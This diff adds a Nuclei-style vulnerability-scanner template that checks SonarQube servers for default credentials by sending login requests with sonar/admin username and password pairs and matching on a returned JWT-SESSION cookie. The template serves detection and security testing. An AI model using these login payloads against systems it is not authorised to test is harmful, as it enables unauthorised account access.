@@ -1,0 +1,44 @@
+id: sonarqube-default-login
+name: SonarQube Default Login - Detect
+author: Ep1cSage
+severity: high
+description: SonarQube contains a default login vulnerability. An attacker can obtain access to user accounts and access sensitive information, modify data, and/or execute unauthorized operations.
+tags:
+- default-login
+- sonarqube
+- vuln
+- nuclei
+references:
+- https://docs.sonarsource.com/sonarqube/9.6/instance-administration/security/#:~:text=When%20installing%20SonarQube%2C%20a%20default,Password%3A%20admin
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /api/authentication/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    login={{username}}&password={{password}}'
+  attack: clusterbomb
+  payloads:
+    username:
+    - sonar
+    - admin
+    password:
+    - sonar
+    - admin
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - len(body) == 0
+    - contains(set_cookie, "JWT-SESSION=")
